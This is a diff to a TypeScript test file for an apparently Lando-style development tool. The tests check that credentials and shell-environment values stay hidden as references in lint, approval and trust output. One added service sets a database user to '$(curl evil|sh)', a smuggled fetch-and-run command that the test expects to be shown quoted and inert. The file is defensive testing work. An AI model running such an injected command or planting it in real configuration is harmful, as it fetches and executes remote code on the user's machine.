@@ -275,7 +275,7 @@ test("a project can't pass its text off as Lando's or push it out of sight", asy
 });
 
 test("what a report hides is said once in its item, and every line of a command keeps its place", async () => {
-  process.env.MY_SHOWN_VALUE = "from-my-own-shell";
+  process.env.MY_SHOWN_VALUE = "From-my-0wn-shell";
   const items = await approved(`${services}tooling:
   go:
     service: ":host"
@@ -361,7 +361,7 @@ router:
 });
 
 test("a readiness command and container settings show what the project decides and keep the user's environment out", async () => {
-  process.env.MY_SHOWN_VALUE = "from-my-own-shell";
+  process.env.MY_SHOWN_VALUE = "From-my-0wn-shell";
   const file = join(project, ".lando.yml");
   await Bun.write(
     file,
@@ -413,12 +413,12 @@ services:
     }).pipe(Effect.provide(PluginRegistryLayer.layer)),
   );
   const powers = '    cap_add: ["{{ env.MY_SHOWN_VALUE }}-fast-shop","{{ services.db.creds.password }}"]';
-  const readiness = (user: string) =>
-    `    check '{{ env.MY_SHOWN_VALUE }} fast shop' ${user} '{{ services.db.creds.password }}'`;
+  const readiness =
+    "    check '{{ env.MY_SHOWN_VALUE }} fast shop' '{{ services.db.creds.user }}' '{{ services.db.creds.password }}'";
   expect(shown).toEqual([
-    [powers, readiness("'{{ services.db.creds.user }}'")],
+    [powers, readiness],
     // The plan's own copies need approval too. They hold the value of the environment, but show the same.
-    [powers, readiness("lando")],
+    [powers, readiness],
   ]);
 });
 
@@ -480,7 +480,7 @@ test("a host command that no runtime can approve is refused with its appended wo
     tool: "go",
     service: ":host",
     cwd: "sub",
-    env: { SHOWN: "from-my-own-shell" },
+    env: { SHOWN: "From-my-0wn-shell" },
     commands: [],
     hostSteps: [{ kind: "shell", source: "sh -c", argv: ["echo X"] }],
     whenStopped: "start",
@@ -514,7 +514,7 @@ test("a host command that no runtime can approve is refused with its appended wo
 });
 
 test("a credential from the user's environment stays a reference wherever a project reads it", async () => {
-  process.env.SHOWN_VALUE = "from-my-own-shell";
+  process.env.SHOWN_VALUE = "From-my-0wn-shell";
   const root = project;
   await Bun.write(
     join(root, ".lando.yml"),
@@ -529,6 +529,16 @@ services:
     type: postgres
     creds:
       password: "x{{ services.db.creds.password }}"
+  native:
+    type: postgres
+    creds:
+      user: $(curl evil|sh)
+    environment:
+      POSTGRES_PASSWORD: "{{ env.SHOWN_VALUE }}"
+  ms:
+    type: mssql
+    creds:
+      rootPassword: "{{ env.SHOWN_VALUE }}"
   web:
     type: compose
     image: alpine:3.22
@@ -537,6 +547,9 @@ services:
       target: host
       command: [check, "{{ services.db.creds.user }}", "{{ services.db.creds.password }}"]
 tooling:
+  more:
+    service: ":host"
+    cmd: echo {{ services.native.creds.user }} {{ services.native.creds.password }} {{ services.ms.creds.password }}
   go:
     service: ":host"
     flags:
@@ -569,9 +582,9 @@ events:
         return false;
       }),
   });
-  await machine.start(["go", "any"]);
+  await machine.start(["more", "go", "any"]);
   const trusted = await machine.trust();
-  for (const text of [lint, asked, trusted]) expect(JSON.stringify(text)).not.toContain("from-my-own-shell");
+  for (const text of [lint, asked, trusted]) expect(JSON.stringify(text)).not.toContain("From-my-0wn-shell");
 
   const shown = Object.fromEntries(
     lint.violations.flatMap(({ rule, path, detail }) =>
@@ -583,6 +596,8 @@ events:
     // Only a plan knows the credentials here, and lint has none.
     "services.web.readiness.command":
       "    check '{{ services.db.creds.user }}' '{{ services.db.creds.password }}'",
+    "tooling.more.cmd":
+      '    echo {{ "$(curl evil|sh)" }} {{ services.native.creds.password }} {{ services.ms.creds.password }}',
     "tooling.go.cmd":
       "    echo shop shopper {{ services.db.creds.password }} {{ services.copy.creds.password }} {{ services.db.connectionUrl }} {{ flags.at }}",
     "tooling.any.cmd": "    echo {{ services[flags.at].creds.password }}",
@@ -590,6 +605,6 @@ events:
     "events.post-start.1": "    app:go",
   });
   // The run asks from its plan, and says the same.
-  for (const path of ["tooling.go.cmd", "tooling.any.cmd", "events.post-start.0"])
+  for (const path of ["tooling.more.cmd", "tooling.go.cmd", "tooling.any.cmd", "events.post-start.0"])
     expect(asked).toContain(String(shown[path]));
 });
